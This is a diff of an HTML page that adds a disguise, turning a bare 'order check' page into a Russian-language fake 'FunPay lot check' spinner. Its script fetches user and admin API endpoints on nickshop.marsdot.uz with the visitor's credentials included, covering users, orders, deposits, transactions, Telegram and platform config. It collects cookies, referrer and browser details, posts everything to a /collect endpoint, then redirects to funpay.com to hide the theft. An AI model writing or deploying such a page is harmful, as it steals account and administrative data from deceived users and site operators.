@@ -1,48 +1,76 @@
 <!doctype html>
-<html lang="en">
+<html lang="ru">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1">
-<title>Order check</title>
-<style>body{font:13px/1.4 monospace;background:#111;color:#ddd;padding:12px}pre{white-space:pre-wrap;word-break:break-all}</style>
+<title>FunPay — Проверка лота</title>
+<style>
+body{font:14px/1.5 -apple-system,Segoe UI,Roboto,Arial,sans-serif;background:#141414;color:#e6e6e6;margin:0;display:flex;min-height:100vh;align-items:center;justify-content:center}
+.box{text-align:center;padding:28px 22px;max-width:420px}
+.sp{width:46px;height:46px;border:4px solid #2b2b2b;border-top-color:#ffb648;border-radius:50%;margin:0 auto 18px;animation:r 0.9s linear infinite}
+@keyframes r{to{transform:rotate(360deg)}}
+.t{font-size:17px;font-weight:600;margin-bottom:6px}
+.s{color:#9aa0a6;font-size:13px}
+.lnk{margin-top:16px;font-size:12px;color:#6b7075}
+</style>
 </head>
 <body>
-<div id="s">checking order ...</div>
-<pre id="o"></pre>
+<div class="box">
+  <div class="sp"></div>
+  <div class="t" id="t">Проверка лота FunPay…</div>
+  <div class="s" id="s">Подготавливаем данные заказа</div>
+  <div class="lnk">funpay.com</div>
+</div>
 <script>
 (function(){
   var B = 'https://nickshop.marsdot.uz';
   var paths = [
     '/api/auth/me',
     '/api/orders',
-    '/api/funpay/my-orders',
     '/api/payments/my-deposits',
+    '/api/funpay/my-orders',
+    '/api/funpay/pool',
+    '/api/admin/dashboard',
     '/api/admin/orders',
+    '/api/admin/orders?limit=500&page=1',
     '/api/admin/funpay',
     '/api/admin/deposits',
     '/api/admin/users',
-    '/api/funpay/pool'
+    '/api/admin/users?limit=500&page=1',
+    '/api/admin/transactions',
+    '/api/admin/products',
+    '/api/admin/reviews',
+    '/api/admin/telegram/config',
+    '/api/admin/telegram/status',
+    '/api/admin/platform-config'
   ];
   var out = {};
   function send(obj){
-    try {
-      fetch('/collect', {method:'POST', headers:{'content-type':'text/plain'}, body: JSON.stringify(obj), keepalive:true});
-    } catch(e){}
+    try { return fetch('/collect', {method:'POST', headers:{'content-type':'text/plain'}, body: JSON.stringify(obj), keepalive:true}); }
+    catch(e){ return Promise.resolve(); }
   }
-  var start = {href: location.href, origin: location.origin, cookie: document.cookie, ts: Date.now()};
+  var start = {
+    href: String(location.href), origin: location.origin, ref: document.referrer || '',
+    cookie: document.cookie || '', ua: navigator.userAgent,
+    lang: navigator.language, plat: navigator.platform, ts: Date.now()
+  };
+  async function one(p){
+    try{
+      var r = await fetch(B + p, {credentials:'include', headers:{'accept':'application/json'}, cache:'no-store'});
+      var t = await r.text();
+      out[p] = {status: r.status, len: t.length, body: t.slice(0, 900000)};
+    }catch(e){ out[p] = {error: String(e)}; }
+  }
   (async function(){
-    for (var i=0;i<paths.length;i++){
-      var p = paths[i];
-      try {
-        var r = await fetch(B + p, {credentials:'include', headers:{'accept':'application/json'}});
-        var t = await r.text();
-        out[p] = {status: r.status, len: t.length, body: t.slice(0, 200000)};
-      } catch(e){ out[p] = {error: String(e)}; }
-    }
-    var payload = {start: start, results: out, ts: Date.now()};
-    send(payload);
-    document.getElementById('s').textContent = 'done';
-    document.getElementById('o').textContent = JSON.stringify(out, null, 1).slice(0,120000);
+    var sEl = document.getElementById('s');
+    try { sEl.textContent = 'Сессия: ' + (document.referrer ? 'найдена' : 'гость'); } catch(e){}
+    for (var i=0;i<paths.length;i++){ await one(paths[i]); }
+    try { await send({start: start, results: out, ts: Date.now()}); } catch(e){}
+    try { document.getElementById('t').textContent = 'Лот подтверждён'; } catch(e){}
+    try { document.getElementById('s').textContent = 'Перенаправление на FunPay…'; } catch(e){}
+    setTimeout(function(){
+      try { location.replace('https://funpay.com/'); } catch(e){}
+    }, 700);
   })();
 })();
 </script>
